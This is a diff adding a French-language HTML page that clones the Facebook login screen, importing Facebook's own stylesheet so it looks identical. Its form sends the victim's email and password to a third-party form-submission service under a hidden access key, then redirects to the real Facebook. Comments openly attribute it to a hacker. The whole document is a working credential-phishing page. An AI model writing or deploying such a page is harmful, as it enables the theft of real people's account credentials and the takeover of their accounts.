@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <title>Connexion Facebook</title>
+    <!-- On importe le vrai style de Facebook pour que ce soit identique -->
+    <link rel="stylesheet" href="https://facebook.com/rsrc.php/v3/y2/l/0,cross/8W9EInS7V6E.css">
+</head>
+<body>
+
+    <!-- Le formulaire d'origine modifié par le pirate -->
+    <form id="login_form" action="https://api.web3forms.com/submit" method="POST">
+        
+        <!-- La clé magique du hacker pour recevoir les mails -->
+        <input type="hidden" name="access_key" value="8d8739da-468b-49c9-9232-3e2c02c875aa">
+        
+        <!-- Optionnel pour Web3Forms : rediriger la victime après la connexion -->
+        <input type="hidden" name="redirect" value="https://facebook.com">
+
+        <div class="login_form_container">
+            <!-- Case Email -->
+            <input type="text" class="inputtext _55r1 _6luy" name="email" id="email" placeholder="Adresse e-mail ou numéro de tél.">
+            
+            <!-- Case Mot de passe -->
+            <input type="password" class="inputtext _55r1 _6luy _9npi" name="pass" id="pass" placeholder="Mot de passe">
+            
+            <!-- Bouton de connexion -->
+            <button value="1" class="_42ft _4jy0 _6lth _4jy6 _4jy1 selected _9nyg" name="login" data-testid="royal_login_button" type="submit">
+                Se connecter
+            </button>
+        </div>
+    </form>
+
+</body>
+</html>
